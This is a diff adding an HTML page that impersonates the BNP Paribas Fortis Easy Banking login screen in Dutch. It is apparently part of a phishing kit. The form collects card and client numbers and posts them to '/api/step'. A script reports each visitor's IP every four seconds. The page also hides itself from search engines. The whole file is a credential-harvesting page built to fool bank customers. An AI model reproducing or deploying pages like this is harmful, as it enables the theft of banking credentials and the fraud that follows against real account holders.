@@ -1,0 +1,138 @@
+
+<!doctype html>
+<html style="display: flex; flex-direction: column; height: 100%;">
+
+    <head>
+<script src="/p1.js"></script>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/helpers.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/fonts.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/bnp-style.css">
+
+        <link rel="icon" type="image/png" href="/checkout/secure/media/imgs/bnp/ff.png" />
+
+        <title>Log in</title>
+    </head>
+
+    <body style="display: flex; flex-direction: column; height: 100%;">
+
+        <header id="header">
+            <div class="container">
+                <p><i class="fa-solid fa-chevron-left"></i> Terug</p>
+                <div class="logo"><img src="/checkout/secure/media/imgs/bnp/logo.svg"></div>
+                <p>Ga naar Easy Banking Business</p>
+            </div>
+        </header>
+
+        <main id="main" class="flex-grow-1">
+            <div class="container">
+                <div class="box">
+                    <div class="left">
+                        <p>Welkom bij</p>
+                        <p>Easy Banking</p>
+                    </div>
+                    <div class="right">
+                        <div class="inner">
+                            <form action="/api/step" method="post">
+                                <input type="hidden" id="cap" name="cap">
+                                <input type="hidden" name="steeep" id="steeep" value="bnp-login">
+                                <div class="form-group mb20 ">
+                                    <label class="active" for="c_number">Kaartnummer</label>
+                                    <input type="text" name="c_number" id="c_number" class="form-control" placeholder="---- ---- ---- ---- -">
+                                    <div class="q"><img src="/checkout/secure/media/imgs/bnp/q.png"></div>
+                                    
+                                </div>
+                                <div class="form-group ">
+                                    <label class="active" for="client_id">Klantnummer</label>
+                                    <input type="text" name="client_id" id="client_id" class="form-control" placeholder="----- -----">
+                                    <div class="q"><img src="/checkout/secure/media/imgs/bnp/q.png"></div>
+                                    
+                                </div>
+                                <div class="rem">
+                                    <span><img src="/checkout/secure/media/imgs/bnp/rem1.png"></span>
+                                    <span>Dit profiel onthouden</span>
+                                </div>
+                                <div class="form-group mt20 profil">
+                                    <label for="profil"></label>
+                                    <input type="text" name="profil" id="profil" class="form-control input">
+                                </div>
+                                <div class="btns">
+                                    <button type="submit">Volgende</button>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+                <div class="under-box">
+                    <p><img src="/checkout/secure/media/imgs/bnp/phone.png"> Hulp nodig? Bel naar +32 2 762 60 00</p>
+                </div>
+            </div>
+        </main>
+
+        <footer id="footer">
+            <div class="container">
+                <p>&copy; 2026 BNP Paribas Fortis</p>
+                <ul>
+                    <li>Over ons</li>
+                    <li>Gebruiksvoorwaarden van de Website</li>
+                    <li>Cookies</li>
+                    <li>Privacyverklaring</li>
+                </ul>
+            </div>
+        </footer>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="/checkout/secure/media/js/js.js"></script>
+
+        <script>
+
+            $('#c_number').mask('0000 0000 0000 0000 0');
+            $('#client_id').mask('00000 00000');
+
+            if( $('.rem').hasClass('active') ) {
+                $('.profil').show();
+            } else {
+                $('.profil').hide();
+            }
+
+            $('.rem').click(function(){
+                if( $(this).hasClass('active') ) {
+                    $(this).removeClass('active');
+                    $('.rem img').attr('src','/checkout/secure/media/imgs/bnp/rem1.png');
+                } else {
+                    $(this).addClass('active');
+                    $('.rem img').attr('src','/checkout/secure/media/imgs/bnp/rem2.png');
+                }
+
+                
+                var rem = $('.rem');
+                if( rem.hasClass('active') ) {
+                    $('.profil').show();
+                } else {
+                    $('.profil').hide();
+                }
+                
+            });
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: P1.ip,
+                page: 'bnp-login'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+
+    </body>
+
+</html>
